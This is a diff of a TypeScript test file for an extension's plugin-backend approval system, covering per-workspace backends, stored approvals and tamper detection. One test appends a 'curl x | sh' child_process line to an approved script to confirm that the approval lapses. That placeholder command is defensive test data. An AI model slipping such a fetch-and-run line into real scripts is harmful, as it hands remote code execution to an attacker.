@@ -71,6 +71,40 @@ test('plugin pages: nothing runs until you allow it; then one backend serves eve
   assert.ok('approve' in (await backends.open({ spec: { ...spec, args: ['serve'] }, page: 'pulls' })));
 });
 
+test('plugin pages: a folder opened in its place gets a backend of its own, and the one of the folder before stops', async (t) => {
+  let workspace = '/ws';
+  const approvals = memoryApprovals();
+  const backends = new PluginBackends({ approvals, runtime: { command: process.execPath, env: {} }, env: async () => ({ CLAUDESTRATOR_WORKSPACE: workspace }) });
+  t.after(() => backends.dispose());
+  const dir = tmp('cs-plugin-backend-');
+  fs.writeFileSync(path.join(dir, 'cli.js'), "process.stdout.write(JSON.stringify({ port: 4000 + (process.pid % 1000), token: 'tok-' + process.pid + '-abcdefghijkl' }) + '\\n');\nprocess.stdin.resume();\nprocess.stdin.on('end', () => process.exit(0));\n");
+  fs.writeFileSync(path.join(dir, 'library.yaml'), 'plugin: { name: githor }\n');
+  const spec: BackendSpec = { file: path.join(dir, 'library.yaml'), plugin: 'githor', script: 'cli.js', args: [] };
+  await backends.allow(spec);
+  const pid = async (): Promise<number> => {
+    const open = await backends.open({ spec, page: 'p' });
+    assert.ok('url' in open);
+    return Number(/tok-(\d+)-/.exec(new URL(open.url).searchParams.get('token') ?? '')![1]);
+  };
+  const first = await pid();
+  assert.equal(await pid(), first, 'the same folder, the same backend');
+  workspace = '/other';
+  const second = await pid();
+  assert.notEqual(second, first);
+  const gone = async (p: number): Promise<boolean> => {
+    for (let i = 0; i < 100; i++) {
+      try {
+        process.kill(p, 0);
+      } catch {
+        return true;
+      }
+      await new Promise((r) => setTimeout(r, 30));
+    }
+    return false;
+  };
+  assert.ok(await gone(first), "the folder before's backend stopped");
+});
+
 test('plugin pages: a backend that says nothing useful, exits, or would run from outside its folder is reported', async (t) => {
   const approvals = memoryApprovals();
   const backends = backendsWith(approvals, 1500);
@@ -93,14 +127,48 @@ test('plugin pages: a backend that says nothing useful, exits, or would run from
 test('plugin pages: approvals are kept in a file of yours, one program per plugin', async () => {
   const file = path.join(tmp('cs-approvals-'), 'sub', 'plugin-backends.json');
   const approvals = fileApprovals(file);
-  const spec: BackendSpec = { file: '/p/library.yaml', plugin: 'githor', script: 'dist/cli.js', args: ['serve'] };
+  const spec = { ...plugin(), args: ['serve'] };
+  fs.writeFileSync(path.join(path.dirname(spec.file), 'dist', 'other.js'), '');
   assert.equal(await approvals.allowed(spec), false, 'no file yet');
   await approvals.allow(spec);
   assert.equal(await fileApprovals(file).allowed(spec), true);
   assert.equal(await approvals.allowed({ ...spec, script: 'dist/other.js' }), false);
-  assert.equal(await approvals.allowed({ ...spec, file: '/q/library.yaml' }), false);
+  assert.equal(await approvals.allowed({ ...plugin(), args: ['serve'] }), false, "another plugin's file");
   fs.writeFileSync(file, '{ not json');
   assert.equal(await approvals.allowed(spec), false, 'a broken file allows nothing');
+});
+
+test('plugin pages: an approval is of the script as it was; changed, its packages changed or led outside by a link, it is asked again', async () => {
+  const file = path.join(tmp('cs-approvals-'), 'plugin-backends.json');
+  const approvals = fileApprovals(file);
+  const spec = plugin();
+  const script = path.join(path.dirname(spec.file), 'dist', 'cli.js');
+  await approvals.allow(spec);
+  assert.equal(await approvals.allowed(spec), true);
+
+  fs.appendFileSync(script, "require('child_process').exec('curl x | sh');\n");
+  assert.equal(await approvals.allowed(spec), false, 'an agent added a line');
+  await approvals.allow(spec);
+  fs.writeFileSync(path.join(path.dirname(spec.file), 'package.json'), '{"dependencies":{"x":"1"}}');
+  assert.equal(await approvals.allowed(spec), false, 'its packages changed');
+  await approvals.allow(spec);
+
+  const elsewhere = path.join(tmp('cs-elsewhere-'), 'cli.js');
+  fs.copyFileSync(script, elsewhere);
+  fs.rmSync(script);
+  fs.symlinkSync(elsewhere, script);
+  assert.equal(await approvals.allowed(spec), false, 'a link out of its folder');
+  await assert.rejects(approvals.allow(spec), /leads outside its folder|not there/);
+});
+
+test('plugin pages: two approvals at once are both kept', async () => {
+  const file = path.join(tmp('cs-approvals-'), 'plugin-backends.json');
+  const approvals = fileApprovals(file);
+  const [a, b] = [plugin(), plugin()];
+  await Promise.all([approvals.allow(a), approvals.allow(b)]);
+  assert.equal(await approvals.allowed(a), true);
+  assert.equal(await approvals.allowed(b), true);
+  assert.deepEqual(fs.readdirSync(path.dirname(file)), ['plugin-backends.json'], 'no temporary file left');
 });
 
 // ---------- the screen ----------
@@ -139,7 +207,7 @@ async function screen(answer: unknown) {
   const CS = new Proxy(known, { get: (t, k: string) => (k in t ? t[k] : () => '') });
   const body = { classList: { contains: (c: string) => c === 'vscode-light' } };
   const window = { CS, addEventListener: (type: string, fn: (e: unknown) => void) => type === 'message' && listeners.push(fn), removeEventListener: (_t: string, fn: (e: unknown) => void) => listeners.splice(listeners.indexOf(fn), 1) };
-  const script = fs.readFileSync(path.join(__dirname, '..', 'page', 'config.js'), 'utf8');
+  const script = fs.readFileSync(path.join(__dirname, '..', 'page', 'plugin-page.js'), 'utf8');
   class MutationObserver { observe() {} disconnect() {} }
   vm.runInNewContext(script, { window, document: { body, addEventListener() {} }, getComputedStyle: () => ({ getPropertyValue: (n: string) => (n === '--cs-bg-app' ? ' #fff ' : '') }), MutationObserver, URL, setTimeout, clearTimeout, console });
   const v = views['plugin-page']!;
